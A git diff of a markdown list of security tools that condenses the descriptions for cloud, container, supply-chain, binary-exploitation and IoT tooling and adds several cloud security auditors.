-- 🏢 **[Wiz](https://www.wiz.io/)** - Agentless cloud security platform that continuously analyzes configurations, vulnerabilities, networks, IAM settings, and secrets across AWS, Azure, and GCP to discover critical issues representing actual risk, with integration into AWS Security Hub.
-- 🔵 **[Microsoft Defender for Cloud](https://azure.microsoft.com/en-us/products/defender-for-cloud)** - Cloud-native application protection platform (CNAPP) that combines CSPM, DevOps security, and cloud workload protection to identify vulnerabilities, misconfigurations, and threats across hybrid and multicloud environments.
-- 🟠 **[Tenable Cloud Security](https://www.tenable.com/products/tenable-cloud-security)** - Identity-intelligent cloud security platform exposing and closing security gaps caused by misconfigurations, risky entitlements, and vulnerabilities, pinpointing toxic combinations of risk with guided remediations and code snippets.
-- 🐙 **[Orca Security](https://orca.security/)** - Agentless cloud security and compliance platform providing asset inventory, vulnerability management, threat detection, and risk assessment across public cloud environments.
-- 📊 **[InsightCloudSec](https://www.rapid7.com/products/insightcloudsec/)** - Continuous security and compliance monitoring across public cloud environments with automated discovery, policy enforcement, and real-time risk identification for cloud infrastructure.
-
+- 🛡️ **[Prowler](https://prowler.com/)** - Multi-cloud security auditing and compliance platform.
+- 🔍 **[ScoutSuite](https://github.com/nccgroup/ScoutSuite)** - Multi-cloud security assessment and misconfiguration scanner.
+- ⚙️ **[CloudSploit](https://github.com/aquasecurity/cloudsploit)** - Detects cloud security risks and compliance issues.
+- 🎯 **[Pacu](https://github.com/RhinoSecurityLabs/pacu)** - AWS penetration testing and exploitation framework.
+- 🧪 **[CloudGoat](https://github.com/RhinoSecurityLabs/cloudgoat)** - Vulnerable cloud environments for hands-on security training.
+- 🧮 **[Steampipe](https://steampipe.io/)** - SQL-based cloud infrastructure querying and compliance tool.
+- 📦 **[Checkov](https://www.checkov.io/)** - Scans Infrastructure as Code for security misconfigurations.
+- 🔐 **[Cloudsplaining](https://cloudsplaining.readthedocs.io/)** - AWS IAM policy analysis and privilege risk detection.
+- 🏢 **[Wiz](https://www.wiz.io/)** - Cloud security platform for vulnerability and risk management.
+- 🔵 **[Microsoft Defender for Cloud](https://azure.microsoft.com/en-us/products/defender-for-cloud)** - Cloud security monitoring and threat protection.
+- 🟠 **[Tenable Cloud Security](https://www.tenable.com/products/tenable-cloud-security)** - Identifies cloud misconfigurations, vulnerabilities, and identity risks.
+- 🐙 **[Orca Security](https://orca.security/)** - Agentless cloud security and compliance monitoring.
+- 📊 **[InsightCloudSec](https://www.rapid7.com/products/insightcloudsec/)** - Cloud risk detection, compliance monitoring, and automated remediation.
+  
 ---
 
 
 ## Container & Kubernetes Security
 
-- 🐳 **[Trivy](https://github.com/aquasecurity/trivy)** - Comprehensive open-source scanner that detects vulnerabilities in OS packages and application dependencies within container images, audits Kubernetes clusters for misconfigurations and exposed secrets, and integrates seamlessly into CI/CD pipelines to prevent vulnerable workloads from reaching production.
-- 🛡️ **[Kubescape](https://github.com/kubescape/kubescape)** - CNCF incubating project providing comprehensive Kubernetes security from development to runtime, with misconfiguration scanning against NSA-CISA, MITRE ATT&CK, and CIS Benchmarks, image vulnerability scanning via Grype, auto-remediation, admission control, and eBPF-based runtime monitoring.
-- 🔍 **[Grype](https://github.com/anchore/grype)** - SBOM-first vulnerability scanner for container images and filesystems from Anchore, featuring threat prioritization with EPSS scores and CISA KEV indicators to help security teams focus on vulnerabilities most likely to be exploited in the wild.
-- 🎯 **[Falco](https://falco.org/)** - CNCF graduated runtime security standard originally created by Sysdig, monitoring syscalls and Kubernetes audit events in real time using eBPF to detect suspicious behaviors like shells spawned inside containers, privileged container creation, and unexpected outbound connections.
-- 🔬 **[Tetragon](https://github.com/cilium/tetragon)** - eBPF-based runtime security tool from Isovalent (now part of Cilium) that enforces policy in-kernel with near-zero overhead, capable of blocking malicious processes outright rather than just alerting on them.
-- 🧬 **[Tracee](https://github.com/aquasecurity/tracee)** - Aqua Security's runtime security tool focusing on forensics and behavioral signature detection, including rootkit and container-escape pattern detection using eBPF.
-- 🔧 **[Kube-bench](https://github.com/aquasecurity/kube-bench)** - Checks whether Kubernetes is deployed according to security best practices as defined in the CIS Kubernetes Benchmark, identifying configuration weaknesses in cluster components.
-- 🕵️ **[Kube-hunter](https://github.com/aquasecurity/kube-hunter)** - Penetration testing tool that hunts for security weaknesses in Kubernetes clusters by discovering and exploiting misconfigurations from an attacker's perspective.
-- 🏗️ **[Open Policy Agent (OPA)](https://www.openpolicyagent.org/)** - Policy engine that streamlines policy application across microservices, Kubernetes, CI/CD processes, and API gateways, allowing policies to be specified as code using Rego for admission control and workload validation.
-- 🌐 **[Calico](https://www.tigera.io/project-calico/)** - Open-source networking solution and network policy engine for containers that operates at layer three, using BGP for packet routing and extending Kubernetes NetworkPolicy API with more granular control over traffic flow.
-- 🕸️ **[Istio](https://istio.io/)** - Open-source service mesh for Kubernetes providing traffic control, security, monitoring, and policy enforcement through sidecar proxies (Envoy) that intercept and manage all incoming and outgoing service traffic.
-- 🧪 **[KubeXHunt](https://pypi.org/project/kubexhunt/)** - Kubernetes post-compromise security assessment tool that maps attack paths from pod to cloud account compromise, with 16 phases covering reconnaissance, RBAC enumeration, network scanning, container escape, and cloud metadata access.
-- 💀 **[CDK](https://github.com/cdk-team/CDK)** - Zero-dependency container penetration toolkit designed for stable exploitation in slimmed containers without OS dependencies, featuring container escape PoCs for capabilities like CAP_DAC_READ_SEARCH and CAP_SYS_MODULE.
-- 🔐 **[Kimera](https://pypi.org/project/kimera/)** - Kubernetes security validation platform from Dynatrace that tests whether security controls actually block attacks, with 40 techniques mapped to MITRE ATT&CK for Containers and support for MCP server integration with AI agents.
-- 📦 **[Jacked](https://github.com/carbonetes/jacked)** - Vulnerability scanner for Docker images, code repositories, and tarballs using CycloneDX SBOM internally, with severity threshold configuration for CI/CD pipeline gating and multiple output formats including SPDX and JSON.
-- 🛠️ **[Kubeaudit](https://github.com/Shopify/kubeaudit)** - Audit tool for Kubernetes clusters detecting misconfigurations and non-compliance with best practices, tailored for Red Hat OpenShift with extensible custom audits and NetworkPolicy analysis.
-- 🧹 **[NodeAgent](https://github.com/kubescape/node-agent)** - Kubescape's runtime security agent using eBPF and Inspektor Gadget for process execution monitoring, file integrity checking, network tracing, SBOM generation, and CEL-based detection rules for threats like crypto mining and container escapes.
+- 🐳 **[Trivy](https://github.com/aquasecurity/trivy)** - Scanner for container vulnerabilities, secrets, and misconfigurations.
+- 🛡️ **[Kubescape](https://github.com/kubescape/kubescape)** - Kubernetes security scanner for compliance, vulnerabilities, and runtime threats.
+- 🔍 **[Grype](https://github.com/anchore/grype)** - Vulnerability scanner for container images and filesystems.
+- 🎯 **[Falco](https://falco.org/)** - Runtime threat detection for containers and Kubernetes.
+- 🔬 **[Tetragon](https://github.com/cilium/tetragon)** - eBPF-based runtime security and threat enforcement.
+- 🧬 **[Tracee](https://github.com/aquasecurity/tracee)** - Runtime security monitoring and container threat detection.
+- 🔧 **[Kube-bench](https://github.com/aquasecurity/kube-bench)** - Audits Kubernetes configurations against CIS benchmarks.
+- 🕵️ **[Kube-hunter](https://github.com/aquasecurity/kube-hunter)** - Identifies Kubernetes security weaknesses through penetration testing.
+- 🏗️ **[Open Policy Agent (OPA)](https://www.openpolicyagent.org/)** - Policy engine for Kubernetes and cloud-native environments.
+- 🌐 **[Calico](https://www.tigera.io/project-calico/)** - Container networking and Kubernetes network policy enforcement.
+- 🕸️ **[Istio](https://istio.io/)** - Service mesh providing traffic management and security for microservices.
+- 🧪 **[KubeXHunt](https://pypi.org/project/kubexhunt/)** - Kubernetes post-compromise assessment and attack-path analysis.
+- 💀 **[CDK](https://github.com/cdk-team/CDK)** - Container penetration testing and escape assessment toolkit.
+- 🔐 **[Kimera](https://pypi.org/project/kimera/)** - Kubernetes security control validation and attack simulation.
+- 📦 **[Jacked](https://github.com/carbonetes/jacked)** - Vulnerability scanner for container images and code repositories.
+- 🛠️ **[Kubeaudit](https://github.com/Shopify/kubeaudit)** - Kubernetes configuration auditing and security checks.
+- 🧹 **[NodeAgent](https://github.com/kubescape/node-agent)** - eBPF-based Kubernetes runtime monitoring and threat detection.
 
 ---
 
 
 ## Supply Chain Security
 
-- 📦 **[SLSA (Supply-chain Levels for Software Artifacts)](https://slsa.dev/)** - A security framework led by the Open Source Security Foundation (OpenSSF) that provides a checklist of standards and controls to prevent tampering, improve integrity, and secure packages across the software supply chain. SLSA v1.2, approved in November 2025, introduced a complete Source Track alongside the existing Build Track, with levels ranging from Build L1 (provenance exists) to Build L3 (hardened build platform) and Source L1 (stable revision identifier) to Source L3 (continuous enforcement of technical controls).
-- 🔐 **[Sigstore](https://www.sigstore.dev/)** - An open-source project for improving software supply chain security that empowers developers to securely sign and verify software artifacts using ephemeral keys, eliminating the need for long-lived key management. Sigstore combines **Cosign** (signing client), **Fulcio** (certificate authority bound to OIDC identities), and **Rekor** (tamper-resistant transparency log) to provide identity-based signing and public auditability for release files, container images, binaries, and SBOMs.
-- 🔗 **[in-toto](https://in-toto.io/)** - A CNCF-graduated framework developed at NYU Tandon that protects the integrity of the software supply chain by verifying each task in the chain is carried out as planned, by authorized personnel only, and that the product is not tampered with in transit. in-toto uses signed layouts and link metadata to create a verifiable record of the entire software development lifecycle, and its Attestation Framework v1 (2025) introduced bundle layers, Resource Descriptors, and Protobuf definitions for language-independent attestation handling.
-- 📄 **[CycloneDX](https://cyclonedx.org/)** - An OWASP-led Software Bill of Materials (SBOM) standard that is lightweight and well-suited for expressing component relationships and vulnerability data. CycloneDX is the recommended choice for security-response-focused supply chain programs, with mature tooling ecosystem support and integration into vulnerability scanners and policy engines.
-- 📋 **[SPDX](https://spdx.dev/)** - A Linux Foundation-maintained SBOM standard that emphasizes license compliance expression, making it popular in regulatory and compliance-focused scenarios. Both SPDX and CycloneDX support JSON and XML formats, and organizations can produce both in parallel depending on their primary focus.
-- ⚙️ **[Ampel](https://github.com/carabiner-dev/ampel)** - A lightweight supply chain policy engine designed to be embedded across the software development lifecycle, verifying unforgeable metadata captured in signed attestations. Ampel works with in-toto attestations and Sigstore bundles, supports SLSA provenance and SBOM gating, and allows policies to be written as code in CEL (Common Expression Language) for checks like "Was this artifact built by my GitHub account?" or "Does my vulnerability report contain HIGH CVEs?".
-- 🏗️ **[Chainloop](https://chainloop.dev/)** - An open-source evidence store for software supply chain attestations, SBOMs, VEX, SARIF, and QA reports. Chainloop provides a SLSA Level 3 compliant single source of truth built on open standards (Sigstore, in-toto, SLSA, OCI), with declarative Workflow Contracts that let Security teams define what evidence developers must provide, while shielding developers from the underlying complexity through simple CI/CD integration.
-- 🛡️ **[OpenSSF Scorecard](https://scorecard.dev/)** - An automated tool from the Open Source Security Foundation that assesses repositories against a set of security heuristics and assigns each check a score from 0 to 10. Scorecard evaluates Branch-Protection, Code-Review, Dangerous-Workflow, Token-Permissions, Pinned-Dependencies, Vulnerabilities, Signed-Releases, and other signals to provide an objective read on how safely a project is maintained before adopting it as a dependency.
-- 🧪 **[Macaron](https://github.com/chainreactors/macaron)** - An open-source framework presented at IEEE that enhances software supply chain security by detecting malicious code and providing comprehensive insights into the construction and provenance of software artifacts. Macaron leverages static analysis to extract metadata from open-source packages, enables build reconstruction, identifies suspicious upstream components, and enforces compliance with the SLSA framework, with capabilities for detecting Python malware in open-source ecosystems.
-- 🔍 **[GardWatch](https://pypi.org/project/gardwatch/)** - A CLI tool that analyzes dependencies for trust, security risks, and quality signals across PyPI, npm, Go, Cargo, Maven, and NuGet. GardWatch uses a composite trust scoring engine (0-100) that factors in malware detection, package age and maturity, download popularity, OpenSSF Scorecard integration, metadata quality, and threat detection for typosquatting and homoglyph attacks.
-- 🧩 **[Chainmail](https://chainmail.saisravancherukuri.com)** - A unified open-source workbench for software supply chain security that brings eight capabilities together in one place. Chainmail introduces a Multi-Dimensional Supply Chain Risk Score (SCRS), a graph-theoretic License Conflict Propagation (LCP) framework, and Automated VEX Generation using PURL-based version-range intersection, producing CSAF 2.0-compliant statements in under two seconds.
-- 📊 **[OWASP Dependency-Check](https://github.com/jeremylong/DependencyCheck)** - A Software Composition Analysis (SCA) tool that identifies project dependencies and checks for known, publicly disclosed vulnerabilities, widely used in CI/CD pipelines for supply chain risk detection.
-- 📜 **[GitLeaks](https://github.com/gitleaks/gitleaks)** - Detects hardcoded secrets, API keys, and sensitive data in Git repositories, helping prevent credential leakage in the software supply chain.
-- 🧮 **[Trivy](https://github.com/aquasecurity/trivy)** - Comprehensive vulnerability scanner for containers, filesystems, Git repositories, and dependencies, with SBOM generation and scanning capabilities for supply chain visibility.
-- 🔬 **[Grype](https://github.com/anchore/grype)** - An SBOM-first vulnerability scanner for container images and filesystems from Anchore, featuring threat prioritization with EPSS scores and CISA KEV indicators for supply chain risk assessment.
-- 📦 **[Syft](https://github.com/anchore/syft)** - A CLI tool and library for generating Software Bills of Materials (SBOMs) from container images and filesystems, supporting CycloneDX and SPDX formats.
+- 📦 **[SLSA](https://slsa.dev/)** - Framework for securing software supply chains and verifying build provenance.
+- 🔐 **[Sigstore](https://www.sigstore.dev/)** - Tools for signing and verifying software artifacts.
+- 🔗 **[in-toto](https://in-toto.io/)** - Framework for verifying software supply chain integrity.
+- 📄 **[CycloneDX](https://cyclonedx.org/)** - SBOM standard for tracking components and vulnerabilities.
+- 📋 **[SPDX](https://spdx.dev/)** - SBOM standard focused on software licensing and compliance.
+- ⚙️ **[Ampel](https://github.com/carabiner-dev/ampel)** - Policy engine for validating supply chain attestations and metadata.
+- 🏗️ **[Chainloop](https://chainloop.dev/)** - Evidence management platform for SBOMs, attestations, and security reports.
+- 🛡️ **[OpenSSF Scorecard](https://scorecard.dev/)** - Automated security assessment tool for open-source repositories.
+- 🧪 **[Macaron](https://github.com/chainreactors/macaron)** - Framework for detecting malicious packages and analyzing software provenance.
+- 🔍 **[GardWatch](https://pypi.org/project/gardwatch/)** - Dependency risk assessment and package trust scoring tool.
+- 🧩 **[Chainmail](https://chainmail.saisravancherukuri.com)** - Toolkit for supply chain risk analysis, license conflicts, and VEX generation.
+- 📊 **[OWASP Dependency-Check](https://github.com/jeremylong/DependencyCheck)** - Identifies vulnerable third-party dependencies.
+- 📜 **[Gitleaks](https://github.com/gitleaks/gitleaks)** - Detects exposed secrets and credentials in Git repositories.
+- 🧮 **[Trivy](https://github.com/aquasecurity/trivy)** - Scanner for vulnerabilities, misconfigurations, secrets, and SBOMs.
+- 🔬 **[Grype](https://github.com/anchore/grype)** - Vulnerability scanner for container images and filesystems.
+- 📦 **[Syft](https://github.com/anchore/syft)** - Generates SBOMs from container images and filesystems.
 
 ---
 
@@ -599,24 +597,23 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ---
 
-
 ## Binary Exploitation
 
-- 🧬 **[pwntools](https://github.com/Gallopsled/pwntools)** - CTF framework and exploit development library providing cyclic pattern generation, ELF parsing, ROP chain building, tube I/O, and assembly/disassembly utilities.
-- 🔍 **[pwndbg](https://github.com/pwndbg/pwndbg)** - GDB and LLDB plugin that makes exploit development and reverse engineering easier with commands like `checksec`, `vmmap`, `search-pattern`, and `telescope` for stack inspection.
-- 🛠️ **[ROPgadget](https://github.com/JonathanSalwan/ROPgadget)** - Searches binaries for ROP gadgets to facilitate return-oriented programming exploitation across ELF, PE, and Mach-O formats.
-- 🎯 **[ropper](https://github.com/sashs/Ropper)** - Displays information about files and finds gadgets for building ROP chains across multiple architectures including x86/x86_64 and ARM.
-- 🧪 **[one_gadget](https://github.com/david942j/one_gadget)** - Finds magic gadgets in libc that spawn a shell with minimal constraints, enabling quick RCE without building full ROP chains.
-- 📊 **[checksec](https://github.com/slimm609/checksec.sh)** - Inspects binary protection mechanisms including RELRO, Stack Canary, NX, PIE, RPATH, RUNPATH, and FORTIFY.
-- 🦅 **[angr](https://github.com/angr/angr)** - Powerful binary analysis platform supporting symbolic execution, concolic testing, and automated vulnerability discovery.
-- 📚 **[how2heap](https://github.com/shellphish/how2heap)** - Repository for learning various heap exploitation techniques with educational examples covering tcache, fastbin, unsortedbin, and house-of attacks.
-- 🔧 **[libc-database](https://github.com/niklasb/libc-database)** - Builds a database of libc offsets to simplify identification of libc versions from leaked addresses during exploitation.
-- 🖥️ **[Ghidra](https://ghidra-sre.org/)** - NSA's open-source reverse engineering suite with decompiler, scripting via PyGhidra, and headless mode for automated binary analysis.
-- 🐛 **[VulnHub Binary Exploitation Repos](https://github.com/TheMalwareGuardian/Binary-Exploitation)** - Curated collection of vulnerable binaries, CVE walkthroughs, and exploitation notes covering stack smashing, SEH chains, egghunters, and x86/x64 differences.
-- 📝 **[Binary Exploitation Writeups](https://github.com/susheel-cybercode/binary-exploitation-writeups)** - CTF-focused collection covering buffer overflow, ret2libc, ROP chains, format strings, and shellcode injection with full exploit code and educational walkthroughs.
-- 🎓 **[picoCTF Binary Exploitation Roadmap](https://picoctfsolutions.com/posts/binary-exploitation-roadmap)** - Structured learning path from foundations (assembly, gdb, pwntools) through stack smashing, mitigations, ROP, and heap exploitation.
-- 🧰 **[CTF Tools](https://github.com/zardus/ctf-tools)** - Setup scripts for security research tools commonly used in binary exploitation and CTF competitions.
-- ⚙️ **[LearnPwn](https://github.com/Adamkadaban/LearnPwn)** - Sample problems and solutions for learning binary exploitation with progressive difficulty.
+- 🧬 **[pwntools](https://github.com/Gallopsled/pwntools)** - Python framework for exploit development and CTF challenges.
+- 🔍 **[pwndbg](https://github.com/pwndbg/pwndbg)** - GDB plugin for debugging and binary exploitation.
+- 🛠️ **[ROPgadget](https://github.com/JonathanSalwan/ROPgadget)** - Finds ROP gadgets in executable binaries.
+- 🎯 **[ropper](https://github.com/sashs/Ropper)** - Gadget discovery tool for building ROP chains.
+- 🧪 **[one_gadget](https://github.com/david942j/one_gadget)** - Finds libc gadgets for shell execution.
+- 📊 **[checksec](https://github.com/slimm609/checksec.sh)** - Identifies binary security protections and mitigations.
+- 🦅 **[angr](https://github.com/angr/angr)** - Binary analysis framework with symbolic execution.
+- 📚 **[how2heap](https://github.com/shellphish/how2heap)** - Practical examples of heap exploitation techniques.
+- 🔧 **[libc-database](https://github.com/niklasb/libc-database)** - Identifies libc versions using leaked addresses and offsets.
+- 🖥️ **[Ghidra](https://ghidra-sre.org/)** - Reverse engineering suite for binary analysis.
+- 🐛 **[Binary Exploitation Repos](https://github.com/TheMalwareGuardian/Binary-Exploitation)** - Collection of vulnerable binaries and exploitation examples.
+- 📝 **[Binary Exploitation Writeups](https://github.com/susheel-cybercode/binary-exploitation-writeups)** - CTF writeups covering common binary exploitation techniques.
+- 🎓 **[picoCTF Binary Exploitation Roadmap](https://picoctfsolutions.com/posts/binary-exploitation-roadmap)** - Learning roadmap for binary exploitation fundamentals and advanced techniques.
+- 🧰 **[CTF Tools](https://github.com/zardus/ctf-tools)** - Setup scripts for common CTF and security research tools.
+- ⚙️ **[LearnPwn](https://github.com/Adamkadaban/LearnPwn)** - Progressive binary exploitation exercises and solutions.
 
 ---
 
@@ -691,89 +688,89 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ## IoT & Embedded Security
 
-- 🔍 **[Fing Desktop](https://www.fing.com/cybersecurity-assessors/)** - Network security assessment tool providing full device inventory in under two minutes, with built-in open port scanning and automated router vulnerability checks for IoT environments.
-- 📡 **[Fing Agent](https://www.fing.com/cybersecurity-assessors/)** - Lightweight continuous monitoring agent deployable on Raspberry Pi, NAS, or Docker for ongoing visibility into IoT device changes and security events between assessment cycles.
-- 🔥 **[Firewalla](https://apps.apple.com/us/app/firewalla/id1180904053)** - Network security appliance and app that discovers vulnerable IoT devices, detects Mirai virus infections, and provides IPS sensors for blocking public scanners and known threat actors.
-- 🧪 **[FirmAE](https://github.com/pr0v3rbs/FirmAE)** - Automated firmware emulation platform that boots extracted Linux-based IoT firmware in QEMU for dynamic testing, enabling runtime vulnerability discovery without physical hardware.
-- 🔬 **[Firmwalker](https://github.com/craigz28/firmwalker)** - Automated sensitive information search tool for extracted firmware filesystems, scanning for credentials, certificates, and configuration secrets.
-- 📦 **[Binwalk](https://github.com/ReFirmLabs/binwalk)** - Firmware analysis tool for identifying and extracting embedded filesystems, compressed archives, and binary components from firmware images, with entropy analysis for encryption detection.
-- 🛠️ **[Ghidra](https://ghidra-sre.org/)** - NSA's open-source reverse engineering framework used for analyzing embedded device binaries across ARM, MIPS, and other architectures, enabling discovery of hardcoded credentials, command injection, and buffer overflow vulnerabilities.
-- 🐛 **[Boofuzz](https://github.com/jtpereyda/boofuzz)** - Network protocol fuzzing framework for discovering memory corruption vulnerabilities in embedded services and daemons.
-- 🐜 **[AFL](https://github.com/google/AFL)** - American Fuzzy Lop coverage-guided fuzzer used for embedded binary fuzzing to uncover crashes and exploitable conditions in IoT firmware.
-- 🔌 **[Bus Pirate](https://buspirate.com/)** - Hardware hacking multi-tool supporting UART, SPI, I2C, and JTAG protocols for interfacing with embedded device debug interfaces and extracting firmware.
-- 📡 **[CH341A Programmer](https://www.amazon.com/s?k=CH341A+programmer)** - Low-cost USB SPI flash programmer commonly used with SOIC-8 clips for dumping NOR flash chips on routers and IoT devices.
-- 🎯 **[KillerBee](https://github.com/riverloopsec/killerbee)** - Zigbee security testing framework for capturing and analyzing Zigbee traffic, testing replay attacks, and checking key exchange security.
-- 📻 **[Ubertooth One](https://ubertooth.readthedocs.io/)** - Open-source Bluetooth monitoring and experimentation platform for BLE security testing, including GATT service enumeration and traffic analysis.
-- 📡 **[nRF Connect](https://www.nordicsemi.com/Products/Development-tools/nRF-Connect-for-mobile)** - BLE enumeration and testing tool for discovering services and characteristics, testing for unauthorized read/write access.
-- 🔧 **[HackRF One](https://greatscottgadgets.com/hackrf/)** - Software Defined Radio platform for Zigbee, Z-Wave, and other RF protocol analysis, supporting protocol layer attacks and manipulation.
-- 📡 **[ApiMote](https://github.com/riverloopsec/apimote)** - Dedicated Zigbee security testing hardware for advanced Zigbee 3.0 penetration testing and vulnerability discovery.
-- 🧪 **[IoT Auditor](https://repositorio.upse.edu.ec/)** - Machine learning-based IoT detection system using ping sweep with Random Forest and Isolation Forest algorithms, correlating with 37,928 manufacturers and 9,832 CVEs for automated vulnerability classification.
-- 📊 **[Nokia Anomaly Detection Pipeline](https://rd.springer.com/)** - ML-based IoT anomaly detection tool that fingerprints normal device sensor behavior and reports deviations in near-real-time, validated in smart manufacturing use cases.
-- 🛡️ **[Misuse Detection ML Toolkit](https://rd.springer.com/)** - Runtime libraries with AI/ML algorithms for training models to detect misuse of software components and systems based on baseline normal behavioral patterns.
-- 📡 **[r-Monitoring](https://rd.springer.com/)** - Comprehensive system monitoring tool for IoT devices providing dynamic file monitoring, process metrics tracking, and network traffic analysis with real-time alerts for suspicious modifications.
-- 🧪 **[TELEMETRY Cyber Range](https://rd.springer.com/)** - AIRBUS-developed commercial platform for evaluating IoT monitoring tools through interactive cybersecurity hybrid environments with simulated traffic and attack patterns.
-- 🔐 **[mitmproxy](https://mitmproxy.org/)** - Interactive HTTPS proxy used for inspecting IoT device traffic and testing privacy and security of ultrasonic scanners and other connected devices.
-- 📡 **[Cooja Simulator](https://github.com/contiki-ng/cooja)** - Contiki OS network simulator for emulating IoT device behavior in resource-constrained environments and implementing attack scenarios.
-- 🧪 **[PureEdgeSim](https://github.com/CharafeddineMechalikh/PureEdgeSim)** - Simulation tool for edge and IoT computing environments, used for evaluating security models and attack scenarios.
-- 🔧 **[picocom](https://github.com/npat-efault/picomoc)** - Minimal serial communication tool used for UART console access to embedded devices, extracting device IDs and boot logs at 115200 baud.
-- 📡 **[mosquitto_sub](https://mosquitto.org/)** - MQTT client for subscribing to IoT device topics, used for testing MQTT broker authentication and topic ACL enforcement.
-- 🧪 **[JTAGulator](https://github.com/grandideastudio/jtagulator)** - Open-source hardware tool for automatically discovering JTAG and UART pin assignments on unknown IoT PCBs by brute-forcing pin permutations.
-- 🔬 **[Firmadyne](https://github.com/firmadyne/firmadyne)** - Automated firmware emulation platform for Linux-based IoT devices, enabling dynamic analysis of extracted firmware in QEMU.
-- 🛠️ **[LinPEAS](https://github.com/carlospolop/PEASS-ng)** - Privilege escalation enumeration script run against extracted IoT filesystems to identify misconfigurations and security weaknesses.
-- 📦 **[S3Scanner](https://github.com/sa7mon/S3Scanner)** - Cloud storage scanner for identifying exposed S3 buckets containing IoT firmware or configuration data.
-- 🔍 **[apktool](https://github.com/iBotPeaches/Apktool)** - Android APK decompiler used to extract firmware bundled in companion mobile app assets for IoT devices.
-- 🧪 **[checksec](https://github.com/slimm609/checksec.sh)** - Binary hardening inspection tool used to check embedded binaries for NX, ASLR, stack canaries, and other security mitigations.
-- 🖥️ **[QEMU](https://www.qemu.org/)** - Emulation platform used with qemu-mips and qemu-mipsel for running extracted embedded binaries in controlled environments for dynamic analysis.
+- 🔍 **[Fing Desktop](https://www.fing.com/cybersecurity-assessors/)** - Network discovery, port scanning, and IoT vulnerability assessment.
+- 📡 **[Fing Agent](https://www.fing.com/cybersecurity-assessors/)** - Continuous IoT device monitoring and network visibility.
+- 🔥 **[Firewalla](https://apps.apple.com/us/app/firewalla/id1180904053)** - Network security appliance for IoT threat detection and intrusion prevention.
+- 🧪 **[FirmAE](https://github.com/pr0v3rbs/FirmAE)** - Automated IoT firmware emulation and dynamic analysis.
+- 🔬 **[Firmwalker](https://github.com/craigz28/firmwalker)** - Scans firmware for credentials, certificates, and sensitive data.
+- 📦 **[Binwalk](https://github.com/ReFirmLabs/binwalk)** - Firmware extraction and binary analysis tool.
+- 🛠️ **[Ghidra](https://ghidra-sre.org/)** - Reverse engineering framework for embedded binaries.
+- 🐛 **[Boofuzz](https://github.com/jtpereyda/boofuzz)** - Protocol fuzzing framework for embedded systems.
+- 🐜 **[AFL](https://github.com/google/AFL)** - Coverage-guided fuzzer for discovering software vulnerabilities.
+- 🔌 **[Bus Pirate](https://buspirate.com/)** - Hardware hacking tool supporting UART, SPI, I2C, and JTAG.
+- 📡 **[CH341A Programmer](https://www.amazon.com/s?k=CH341A+programmer)** - USB programmer for reading and writing SPI flash chips.
+- 🎯 **[KillerBee](https://github.com/riverloopsec/killerbee)** - Zigbee traffic analysis and security testing framework.
+- 📻 **[Ubertooth One](https://ubertooth.readthedocs.io/)** - Open-source Bluetooth monitoring and analysis platform.
+- 📡 **[nRF Connect](https://www.nordicsemi.com/Products/Development-tools/nRF-Connect-for-mobile)** - BLE service discovery and security testing tool.
+- 🔧 **[HackRF One](https://greatscottgadgets.com/hackrf/)** - SDR platform for wireless protocol analysis and testing.
+- 📡 **[ApiMote](https://github.com/riverloopsec/apimote)** - Hardware platform for Zigbee security testing.
+- 🧪 **[IoT Auditor](https://repositorio.upse.edu.ec/)** - ML-based IoT device detection and vulnerability classification.
+- 📊 **[Nokia Anomaly Detection Pipeline](https://rd.springer.com/)** - Machine learning-based IoT anomaly detection.
+- 🛡️ **[Misuse Detection ML Toolkit](https://rd.springer.com/)** - ML toolkit for detecting abnormal software behavior.
+- 📡 **[r-Monitoring](https://rd.springer.com/)** - IoT monitoring for files, processes, and network activity.
+- 🧪 **[TELEMETRY Cyber Range](https://rd.springer.com/)** - Cyber range for evaluating IoT security monitoring solutions.
+- 🔐 **[mitmproxy](https://mitmproxy.org/)** - Interactive proxy for inspecting and testing IoT network traffic.
+- 📡 **[Cooja Simulator](https://github.com/contiki-ng/cooja)** - Simulator for IoT networks and embedded device testing.
+- 🧪 **[PureEdgeSim](https://github.com/CharafeddineMechalikh/PureEdgeSim)** - Simulation platform for edge and IoT computing.
+- 🔧 **[picocom](https://github.com/npat-efault/picocom)** - Serial terminal for embedded device debugging.
+- 📡 **[Mosquitto](https://mosquitto.org/)** - MQTT client and broker for IoT communication testing.
+- 🧪 **[JTAGulator](https://github.com/grandideastudio/jtagulator)** - Hardware tool for identifying JTAG and UART pinouts.
+- 🔬 **[Firmadyne](https://github.com/firmadyne/firmadyne)** - Automated Linux-based firmware emulation and analysis.
+- 🛠️ **[LinPEAS](https://github.com/carlospolop/PEASS-ng)** - Enumeration script for identifying privilege escalation weaknesses.
+- 📦 **[S3Scanner](https://github.com/sa7mon/S3Scanner)** - Scanner for identifying exposed AWS S3 buckets.
+- 🔍 **[Apktool](https://github.com/iBotPeaches/Apktool)** - Android APK reverse engineering and resource extraction.
+- 🧪 **[checksec](https://github.com/slimm609/checksec.sh)** - Checks binary security protections and hardening.
+- 🖥️ **[QEMU](https://www.qemu.org/)** - Emulation platform for embedded firmware and binary analysis.
 
 ---
 
 
 ## Automotive Security
 
-- 🐍 **[CANToolz](https://github.com/eik00d/CANToolz)** - Modular CAN bus analysis framework using a pipe system to chain modules for ECU discovery, Man-in-the-Middle testing, fuzzing, brute-forcing, and scanning in black-box automotive security assessments.
-- 🦌 **[Caring Caribou](https://github.com/CaringCaribou/caringcaribou)** - Zero-knowledge CAN bus exploration tool that can be dropped onto any automotive network to discover services, dump traffic, fuzz messages, and enumerate UDS diagnostic services across ECUs.
-- 🛠️ **[can-utils](https://github.com/linux-can/can-utils)** - Essential SocketCAN userspace utilities suite including `candump` for traffic capture, `cansend` for frame injection, `cangen` for fuzzing, and `canplayer` for replay attacks against CAN networks.
-- 📡 **[CANable / CANtact](https://canable.io/)** - Low-cost USB-to-CAN hardware adapters that provide SocketCAN-compatible interfaces for Linux-based automotive security testing, supporting both monitoring and message injection.
-- 🔧 **[HydraLink](https://www.crowdsupply.com/dissecto/hydralink)** - Compact USB 3.0 to Automotive Ethernet (100BASE-T1 and 1000BASE-T1) interface designed for security researchers, enabling wire-speed packet forwarding, Man-in-the-Middle bridging, and SOME/IP fuzzing with full open-source driver support.
